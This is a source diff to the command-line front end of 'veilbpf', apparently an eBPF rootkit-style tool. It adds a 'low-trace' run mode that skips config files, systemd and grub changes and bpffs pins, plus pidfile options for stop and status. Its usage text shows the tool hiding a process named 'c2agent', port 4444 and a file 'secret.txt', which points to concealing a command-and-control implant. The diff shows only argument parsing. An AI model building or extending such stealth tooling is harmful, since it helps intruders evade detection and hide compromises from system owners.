@@ -13,13 +13,18 @@ static void usage(FILE *f)
 "Usage: veilbpf <command> [options]\n"
 "\n"
 "Commands:\n"
+"  run [options]        low-trace parameterized mode: no config file, no\n"
+"                       systemd/grub changes, no pins by default\n"
+"                       e.g. veilbpf run --comm c2agent --port 4444 --name secret.txt -d\n"
+"                       (see: veilbpf run --help)\n"
 "  daemon [-c FILE] [--force-legacy] [--no-lsm] [--no-pin] [-v]\n"
-"                       run in foreground (daemonize via systemd or &)\n"
+"                       run in foreground from a config file\n"
 "                       --force-legacy: force the fully-inlined, pre-5.10\n"
 "                       compatible BPF build; --no-lsm: skip LSM companion;\n"
 "                       --no-pin: do not pin links/maps to bpffs\n"
-"  stop                 stop a running daemon and remove pinned state\n"
-"  status [-c FILE]     show daemon/pin/config/stats summary\n"
+"  stop [--pidfile FILE]  stop a running daemon and remove pinned state\n"
+"  status [-c FILE] [--pidfile FILE]\n"
+"                       show daemon/pin/config/stats summary\n"
 "  doctor [-v]          print kernel capability report\n"
 "  install [--config FILE]\n"
 "                       install binary, config, systemd service and start\n"
@@ -55,7 +60,9 @@ int main(int argc, char **argv)
 		usage(stdout);
 		return 0;
 	}
-	if (!strcmp(cmd, "daemon") || !strcmp(cmd, "run")) {
+	if (!strcmp(cmd, "run") || !strcmp(cmd, "quick"))
+		return cmd_run(argc, argv);
+	if (!strcmp(cmd, "daemon")) {
 		for (int i = 2; i < argc; i++) {
 			if (!strcmp(argv[i], "-c") || !strcmp(argv[i], "--config")) {
 				if (++i >= argc) {
@@ -78,14 +85,33 @@ int main(int argc, char **argv)
 		}
 		return cmd_daemon(conf, force_legacy, no_lsm, no_pin, verbose);
 	}
-	if (!strcmp(cmd, "stop"))
-		return cmd_stop();
+	if (!strcmp(cmd, "stop")) {
+		const char *pidfile = NULL;
+
+		for (int i = 2; i < argc; i++) {
+			if (!strcmp(argv[i], "--pidfile") && i + 1 < argc)
+				pidfile = argv[++i];
+			else {
+				fprintf(stderr, "veilbpf: unknown stop option %s\n", argv[i]);
+				return 2;
+			}
+		}
+		return cmd_stop(pidfile);
+	}
 	if (!strcmp(cmd, "status")) {
+		const char *pidfile = NULL;
+
 		for (int i = 2; i < argc; i++) {
 			if ((!strcmp(argv[i], "-c") || !strcmp(argv[i], "--config")) && i + 1 < argc)
 				conf = argv[++i];
+			else if (!strcmp(argv[i], "--pidfile") && i + 1 < argc)
+				pidfile = argv[++i];
+			else {
+				fprintf(stderr, "veilbpf: unknown status option %s\n", argv[i]);
+				return 2;
+			}
 		}
-		return cmd_status(conf);
+		return cmd_status(conf, pidfile);
 	}
 	if (!strcmp(cmd, "doctor"))
 		return cmd_doctor(argc > 2 && !strcmp(argv[2], "-v"));
